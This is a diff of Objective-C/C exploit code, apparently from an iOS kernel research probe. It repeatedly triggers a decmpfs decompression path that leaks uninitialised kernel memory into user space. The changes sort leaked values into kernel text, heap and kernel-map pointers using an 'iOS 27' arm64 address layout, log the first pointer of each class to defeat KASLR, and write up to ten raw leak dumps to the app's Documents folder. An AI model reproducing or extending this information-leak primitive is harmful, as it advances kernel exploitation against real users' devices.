@@ -36,8 +36,16 @@ static NSString *DecDocs(void) {
     return d.firstObject ?: NSTemporaryDirectory();
 }
 
-static int DecIsKernelPtr(uint64_t q) {
-    return (q >> 48) == 0xffff;
+// Classify a leaked qword against the iOS 27 arm64 kernel VA layout we
+// observed in the panic log:
+//   0xfffffff0........  static text/data (KASLR-shifted)
+//   0xffffffde........  heap: thread stacks, kalloc
+//   0xfffffe00........  kernel map
+static int DecPtrClass(uint64_t q) {
+    if (q >= 0xfffffff000000000ULL && q < 0xfffffff200000000ULL) return 1;
+    if (q >= 0xffffffde00000000ULL && q < 0xfffffff000000000ULL) return 2;
+    if (q >= 0xfffffe0000000000ULL && q < 0xffffffe000000000ULL) return 3;
+    return 0;
 }
 
 void ProbeDecmpfs(void) {
@@ -112,8 +120,10 @@ void ProbeDecmpfs(void) {
     uint64_t best_nz = 0;
     int best_i = -1;
     uint64_t kern_total = 0;
-    uint64_t sample_vals[16] = {0};
-    int sample_n = 0;
+    int saved = 0;
+
+    // first value seen per class, for the log
+    uint64_t first_s = 0, first_h = 0, first_k = 0;
 
     for (int it = 0; it < DEC_LOOPS; it++) {
         madvise(m, DEC_SIZE, MADV_WILLNEED);
@@ -122,41 +132,43 @@ void ProbeDecmpfs(void) {
 
         const uint8_t *leak = m + 16;       // chunk0 wrote 16 bytes only
         size_t n = DEC_CHUNK - 16;
-        uint64_t nz = 0, kn = 0;
-        uint64_t first_k = 0;
+        uint64_t nz = 0, cs = 0, ch = 0, ck = 0;
         for (size_t k = 0; k < n; k++) if (leak[k]) nz++;
         for (size_t k = 0; k + 8 <= n; k += 8) {
             uint64_t q; memcpy(&q, leak + k, 8);
-            if (DecIsKernelPtr(q)) { kn++; if (!first_k) first_k = q; }
+            int c = DecPtrClass(q);
+            if (c == 1) { cs++; if (!first_s) first_s = q; }
+            else if (c == 2) { ch++; if (!first_h) first_h = q; }
+            else if (c == 3) { ck++; if (!first_k) first_k = q; }
         }
-        if (kn && sample_n < 16) sample_vals[sample_n++] = first_k;
 
         int sanity_aa = (m[0] == 0xAA && m[1] == 0xAA && m[15] == 0xAA);
         int sanity_bb = (m[DEC_CHUNK + 1] == 0xBB);
+        int own_fill = (leak[0] == 0xBB && leak[1] == 0xBB && leak[2] == 0xBB && leak[3] == 0xBB);
 
-        if (it < 8 || it % 8 == 0 || nz > best_nz) {
-            [[ProbeLog shared] log:@"decmpfs: it=%d nz=%llu/65520 kernptr=%llu firstk=0x%016llx aa=%d bb=%d head=%02x%02x%02x%02x",
-                it, (unsigned long long)nz, (unsigned long long)kn,
-                (unsigned long long)first_k, sanity_aa, sanity_bb,
-                leak[0], leak[1], leak[2], leak[3]];
-        }
+        [[ProbeLog shared] log:@"decmpfs: it=%d nz=%llu s=%llu h=%llu km=%llu aa=%d bb=%d head=%08x",
+            it, (unsigned long long)nz, (unsigned long long)cs, (unsigned long long)ch,
+            (unsigned long long)ck, sanity_aa, sanity_bb,
+            (unsigned)(leak[0] | leak[1]<<8 | leak[2]<<16 | leak[3]<<24)];
 
-        if ((int)nz > (int)best_nz) {
-            best_nz = nz; best_i = it;
+        if (cs && !first_s) first_s = 0;
+        if ((int)nz > (int)best_nz) { best_nz = nz; best_i = it; }
+
+        // Keep rounds that are neither our own 0xBB fill nor empty.
+        if (!own_fill && nz > 256 && saved < 10) {
+            NSString *fn = [NSString stringWithFormat:@"leak_%02d.bin", it];
             NSData *d = [NSData dataWithBytes:leak length:n];
-            [d writeToFile:[docs stringByAppendingPathComponent:@"leak_sample.bin"] atomically:YES];
+            if ([d writeToFile:[docs stringByAppendingPathComponent:fn] atomically:YES]) saved++;
         }
-        kern_total += kn;
+        kern_total += cs + ch + ck;
 
         msync(m, DEC_SIZE, MS_INVALIDATE);   // evict; next loop decodes again
     }
 
-    [[ProbeLog shared] log:@"decmpfs: summary loops=%d best_nz=%llu at it=%d kernptr_total=%llu",
-        DEC_LOOPS, (unsigned long long)best_nz, best_i, (unsigned long long)kern_total];
-    for (int i = 0; i < sample_n; i++) {
-        [[ProbeLog shared] log:@"decmpfs: kernptr[%d]=0x%016llx", i,
-            (unsigned long long)sample_vals[i]];
-    }
+    [[ProbeLog shared] log:@"decmpfs: summary loops=%d best_nz=%llu at it=%d kernptr_total=%llu saved=%d",
+        DEC_LOOPS, (unsigned long long)best_nz, best_i, (unsigned long long)kern_total, saved];
+    [[ProbeLog shared] log:@"decmpfs: first_s=0x%016llx first_h=0x%016llx first_k=0x%016llx",
+        (unsigned long long)first_s, (unsigned long long)first_h, (unsigned long long)first_k];
 
     munmap(m, DEC_SIZE);
     close(fd);
